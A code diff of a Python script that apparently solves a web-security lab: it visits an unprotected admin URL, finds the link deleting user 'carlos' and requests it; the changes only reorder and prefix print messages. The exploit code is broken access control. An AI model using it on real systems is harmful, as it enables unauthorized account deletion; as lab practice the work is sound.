@@ -23,14 +23,14 @@ print("=" * 60)
 
 response = session.get(urljoin(base_url, disallow_url))
 
+print("Getting carlos delete link: ")
+
 soup = BeautifulSoup(response.text, "html.parser")
 
 link = soup.find(
     "a",
     href=lambda href: href and "username=carlos" in href
 )
-
-print("Getting carlos delete link: ")
 
 if link:
     carlos_delete_link = link["href"]
@@ -41,9 +41,9 @@ print("=" * 60)
 response = session.get(urljoin(base_url, carlos_delete_link))
 
 if "User deleted successfully!" in response.text:
-    print("User deleted successfully")
+    print("[+] User deleted successfully")
 else:
-    print("User deletion failed")
+    print("[-] User deletion failed")
 
 response = session.get(base_url)
 # print(response.text)
